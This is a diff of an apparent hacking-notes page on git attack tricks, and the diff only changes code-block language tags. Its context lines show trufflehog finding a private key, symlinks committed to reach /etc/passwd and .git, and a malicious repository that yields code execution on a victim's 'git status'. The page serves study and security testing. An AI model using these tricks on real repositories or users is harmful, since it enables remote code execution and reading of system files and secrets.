@@ -60,7 +60,7 @@ Then use the source code to perform more targeted attacks, or look for secrets, 
 
 The [`trufflehog`](https://github.com/trufflesecurity/trufflehog) tool can also be useful for large repositories where manually searching would take too long. It has a few built-in formats for credentials like private keys or AWS secrets. Run it locally on a cloned repository like this:
 
-<pre class="language-bash"><code class="lang-bash"><strong>$ trufflehog git file://.
+<pre class="language-bash"><code class="lang-shellscript"><strong>$ trufflehog git file://.
 </strong>Found unverified result 🐷🔑❓
 Detector Type: PrivateKey
 Raw result: -----BEGIN RSA PRIVATE KEY-----
@@ -94,7 +94,7 @@ Git is a very flexible system, allowing many settings to be changed to decide ho
 ```
 {% endcode %}
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ git status
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ git status
 </strong>uid=1001(user) gid=1001(user) groups=1001(user)
 ...
 </code></pre>
@@ -124,7 +124,7 @@ Various tricks including bare repos, symlinks and argument injection
 
 A little-known feature of git is that symlinks can also be tracked, with **any destination**, even outside the worktree. If some application reads or writes files after cloning a malicious repository, that can follow symlinks and read/write into the broader filesystem.
 
-<pre class="language-bash" data-title="Git repository containing symlinks" data-overflow="wrap"><code class="lang-bash">$ git init
+<pre class="language-bash" data-title="Git repository containing symlinks" data-overflow="wrap"><code class="lang-shellscript">$ git init
 <strong>$ ln -s /etc/passwd link
 </strong><strong>$ ln -s .git link2
 </strong>$ git add .
@@ -191,7 +191,7 @@ git daemon --verbose --export-all --base-path=.
 
 Any victim who now clones this repository and deletes a critical git file like `.git/HEAD` opens themselves up for RCE on the next git command:
 
-<pre class="language-bash" data-title="Victim" data-overflow="wrap"><code class="lang-bash">$ git clone git://127.0.0.1/ &#x26;&#x26; cd 127.0.0.1
+<pre class="language-bash" data-title="Victim" data-overflow="wrap"><code class="lang-shellscript">$ git clone git://127.0.0.1/ &#x26;&#x26; cd 127.0.0.1
 <strong>$ rm .git/HEAD
 </strong>$ git status
 uid=1000(user) gid=1000(user) groups=1000(user)
